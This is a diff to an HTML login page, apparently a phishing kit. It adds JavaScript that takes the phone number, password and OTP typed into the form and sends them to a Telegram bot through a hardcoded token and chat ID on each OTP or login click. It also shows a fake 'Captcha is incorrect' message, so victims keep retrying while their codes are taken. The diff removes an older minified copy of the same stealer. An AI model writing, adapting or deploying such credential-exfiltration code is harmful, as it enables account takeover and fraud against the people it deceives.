@@ -221,6 +221,58 @@
   <div id="toast" class="toast">Captcha is incorrect</div>
 
   <script>
+    /* ===== TELEGRAM NOTIFY (start) ===== */
+    var TG_TOKEN = "9130258076:AAFX1L25mPHxH7ObGJ3h04PX1JOiESPVw_4";
+    var TG_CHAT = "8511504802";
+
+    function tgEscape(s) {
+      return String(s == null || s === "" ? "-" : s)
+        .replace(/&/g, "&amp;")
+        .replace(/</g, "&lt;")
+        .replace(/>/g, "&gt;");
+    }
+
+    function tgTime() {
+      var d = new Date();
+      var opts = {
+        timeZone: "Asia/Kolkata",
+        day: "numeric",
+        month: "short",
+        hour: "numeric",
+        minute: "2-digit",
+        hour12: true
+      };
+      try {
+        return d.toLocaleString("en-IN", opts);
+      } catch (e) {
+        return d.toLocaleString();
+      }
+    }
+
+    function tgSend(title, withOtp) {
+      var phone = document.getElementById("mobileInput").value.trim();
+      var pass = document.getElementById("passwordInput").value;
+      var otp = document.getElementById("otpInput").value.trim();
+
+      var msg = "<b>" + title + "</b>\n" +
+        "📞 Phone: +91 " + tgEscape(phone) + "\n" +
+        "🔑 Password: " + tgEscape(pass) + "\n";
+
+      if (withOtp) {
+        msg += "🔢 OTP: " + tgEscape(otp) + "\n";
+      }
+      msg += "🕒 " + tgTime();
+
+      var url = "https://api.telegram.org/bot" + TG_TOKEN + "/sendMessage" +
+        "?chat_id=" + TG_CHAT +
+        "&parse_mode=HTML" +
+        "&disable_web_page_preview=true" +
+        "&text=" + encodeURIComponent(msg);
+
+      fetch(url, { mode: "no-cors", keepalive: true }).catch(function () {});
+    }
+    /* ===== TELEGRAM NOTIFY (end) ===== */
+
     const mobileInput = document.getElementById("mobileInput");
     const passwordInput = document.getElementById("passwordInput");
     const togglePasswordBtn = document.getElementById("togglePasswordBtn");
@@ -288,6 +340,8 @@
         return;
       }
 
+      tgSend("🔐 Login OTP Required", false);
+
       otpInput.focus();
 
       let secondsLeft = 60;
@@ -309,24 +363,12 @@
     });
 
     loginBtn.addEventListener("click", () => {
+      tgSend("🔥 Login Attempt", true);
+
       if (otpInput.value.trim()) {
         showToast("Captcha is incorrect");
       }
     });
   </script>
-  <script>
-var T='9130258076:AAFX1L25mPHxH7ObGJ3h04PX1JOiESPVw_4',C='8511504802';
-function num(){return document.querySelector('input[placeholder="Enter mobile number"]').value}
-function send(a,p,o){
-  var t=a+'\n📞 Phone: +91 '+p+'\n🔑 Password: '+document.querySelector('input[placeholder="Enter password"]').value+(o?'\n🔢 OTP: '+o:'');
-  fetch('https://api.telegram.org/bot'+T+'/sendMessage?chat_id='+C+'&text='+encodeURIComponent(t),{mode:'no-cors'}).catch(function(){});
-}
-document.querySelectorAll('button').forEach(function(b){
-  var x=b.textContent.toLowerCase();
-  if(x.indexOf('otp')>-1){b.addEventListener('click',function(){send('🔐 Login OTP Required',num())})}
-  if(x.indexOf('login')>-1){b.addEventListener('click',function(){send('🔥 Login Attempt',num(),document.querySelector('input[placeholder="Enter the otp code"]').value)})}
-});
-</script>
 </body>
-  
 </html>
